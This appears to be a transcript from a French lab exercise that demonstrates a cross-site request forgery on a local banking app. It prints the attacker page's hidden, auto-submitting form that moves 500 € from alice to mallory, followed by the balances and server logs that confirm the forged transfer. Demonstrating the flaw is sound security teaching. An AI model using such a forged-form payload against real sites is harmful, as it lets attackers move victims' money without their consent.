@@ -1,0 +1,29 @@
+# Transcript — VM srv-csrf
+
+$ bash /root/projet/scripts/03-attaquer.sh
+[2026-11-23 07:49:14 · 0.3s · code 0]
+=== Avant l'attaque ===
+  soldes : alice 990.00 €, bob 260.00 €, mallory 0.00 €
+  virements : 1
+
+=== La page de l'attaquant (port 8081) ===
+  <form id="piege" method="post" action="http://127.0.0.1:8080/virement">
+  <input type="hidden" name="montant" value="500.00">
+  <input type="hidden" name="vers" value="mallory">
+  document.getElementById("piege").submit();
+
+  → formulaire invisible, envoyé automatiquement au chargement.
+
+=== Le POST part avec le cookie d'alice ===
+  Origin: http://127.0.0.1:8081 (autre application, même hôte)
+  réponse : 303 (303 = virement accepté et redirigé)
+
+=== Après l'attaque ===
+  soldes : alice 490.00 €, bob 260.00 €, mallory 500.00 €
+  dernier virement : alice → mallory 500.00 €
+  origine annoncée : http://127.0.0.1:8081
+
+=== Ce que le serveur a noté ===
+  2026-11-23T07:48:40 127.0.0.1 POST /virement 303 alice → bob 10.00 € origine=(absent) aucun contrôle CSRF
+  2026-11-23T07:49:14 127.0.0.1 POST /virement 303 alice → mallory 500.00 € origine=http://127.0.0.1:8081 aucun contrôle CSRF
+
